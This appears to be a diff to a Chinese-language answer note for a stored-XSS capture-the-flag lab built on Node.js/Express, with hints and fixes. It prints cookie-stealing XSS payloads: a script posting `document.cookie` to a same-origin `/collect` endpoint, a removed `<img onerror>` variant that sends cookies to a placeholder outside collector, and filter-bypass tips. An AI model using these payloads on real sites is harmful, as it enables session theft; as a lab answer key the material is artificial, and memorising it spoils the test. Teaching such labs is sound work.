@@ -1,13 +1,17 @@
 # xss-node-express 存储型XSS（Node.js / Express）
 
-> 依据：`meta.json`（category=XSS，difficulty=medium，hint=留言会被保存并展示给管理员，构造脚本让管理员访问时带回敏感信息）。
+> 已按 `challenges/xss-node-express/README.md` 校准。入口：`POST /api/comments`（JSON `{"nickname","content"}`）或首页表单；flag 在管理员 Cookie `admin_flag`（非 HttpOnly）；回传接收端 `/collect?data=`，查看 `/api/collections`。
 
-- 漏洞点：留言写入数据库，渲染页面时未转义直接拼 HTML；管理员 bot 会带 Cookie（含 flag 或敏感信息）访问留言列表页。
-- 预期解法：提交 `<script>fetch('/api/notes?c='+document.cookie)</script>`（把 Cookie 存回自己可见的地方），或用 `<img src=x onerror="fetch('http://你的收集地址/?c='+document.cookie)">`；没有外网收集点时优先打回同源的留言接口，再自己查看。
+- 漏洞点：留言板用 EJS `<%- comment.content %>` 原样输出，存储型 XSS；每条新留言都会自动排队触发管理员审核机器人访问首页，机器人已登录并带 `admin_flag` Cookie。
+- 预期解法：
+  ```html
+  <script>fetch('/collect?data=' + encodeURIComponent(document.cookie))</script>
+  ```
+  作为留言 content 提交（nickname 任意）→ 等约 3~6 秒机器人访问 → 查看 `GET /api/collections`（或 `/api/comments`、`/inbox`），从 `data` 里取 `admin_flag=...` 即 flag。
 - 常见错误：
-  1. 用了 `javascript:` 或 `onclick` 之类需要用户交互的写法，bot 不会点；
-  2. 标签被过滤 → 换 `<img onerror>`、`<svg onload>`、大小写/双写绕过；
-  3. 外带地址用了 bot 访问不到的地址；
-  4. 提交后没等管理员 bot 访问就急着提交 flag。
-- 分级提示要点：L1 "你的输入最后会出现在谁的浏览器里？"；L2 点出脚本要自动执行并把 cookie 带回来；L3 总结。
-- 修复建议：输出转义/模板引擎自动转义；CSP；Cookie 加 HttpOnly；富文本白名单过滤。
+  1. 用了需要点击的写法（`onclick`）或 `javascript:` → 机器人只访问不点；应使用 `<script>` 或 `<img src=x onerror=...>`；
+  2. 外带到外部收集服务（机器人容器访问不到）→ 回传到同源 `/collect`；
+  3. 提交完立刻查 → 等 3~6 秒（可查 `GET /api/bot/status` 的 `state`）；
+  4. 只回传 `document.cookie` 没编码 → `encodeURIComponent` 避免特殊字符截断。
+- 分级提示要点：L1 你写的留言最终出现在谁的浏览器里；L2 脚本要自动执行并把 Cookie 带回同源 `/collect`；L3 总结。
+- 修复建议：模板输出转义（`<%= %>` 或转义函数）；CSP 禁内联脚本；Cookie 加 `HttpOnly`；录入端白名单清洗。EOF
